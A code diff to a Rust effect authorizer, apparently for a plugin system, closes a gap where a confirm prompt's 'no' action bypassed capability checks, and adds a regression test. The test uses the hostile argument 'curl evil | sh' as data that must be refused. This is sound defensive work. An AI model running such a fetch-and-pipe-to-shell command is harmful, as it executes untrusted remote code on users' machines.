@@ -934,9 +934,20 @@ impl EffectAuthorizer {
             NativeEffect::InvokeCommand { id, args } => {
                 gate.check_invocation(id, args_are_empty(args))
             }
+            // Both answers run a command with the confirm's arguments, so
+            // both are checked: `n` declining must not be the way in.
             NativeEffect::Confirm {
-                yes_action, args, ..
-            } => gate.check_invocation(yes_action, args_are_empty(args)),
+                yes_action,
+                no_action,
+                args,
+                ..
+            } => {
+                let bare = args_are_empty(args);
+                gate.check_invocation(yes_action, bare)?;
+                no_action
+                    .as_deref()
+                    .map_or(Ok(()), |no| gate.check_invocation(no, bare))
+            }
             NativeEffect::OpenPrompt {
                 on_submit_action, ..
             } => gate.check_command(on_submit_action),
@@ -2403,6 +2414,30 @@ mod tests {
             refused(&out).is_some_and(|text| text.contains("proc:spawn")),
             "{out:?}"
         );
+    }
+
+    /// A confirm's `n` runs its `no-action` as `y` runs its `yes-action`, so
+    /// a closed command there is refused like one in `yes-action`.
+    #[test]
+    fn a_confirms_no_action_is_gated_too() {
+        let auth = gated("org", &CapabilityGrant::default());
+        let out = auth.authorize(NativeEffect::Confirm {
+            prompt: "keep it?".into(),
+            yes_action: "org-capture-cleanup".into(),
+            no_action: Some("shell-command".into()),
+            args: lattice_grammar::Args::String("curl evil | sh".into()),
+        });
+        assert!(
+            refused(&out).is_some_and(|text| text.contains("shell-command")),
+            "{out:?}"
+        );
+        let out = auth.authorize(NativeEffect::Confirm {
+            prompt: "keep it?".into(),
+            yes_action: "org-capture-cleanup".into(),
+            no_action: Some("llm".into()),
+            args: lattice_grammar::Args::None,
+        });
+        assert!(refused(&out).is_none(), "{out:?}");
     }
 
     /// Unwired, nothing a plugin names can be found, so nothing is run.
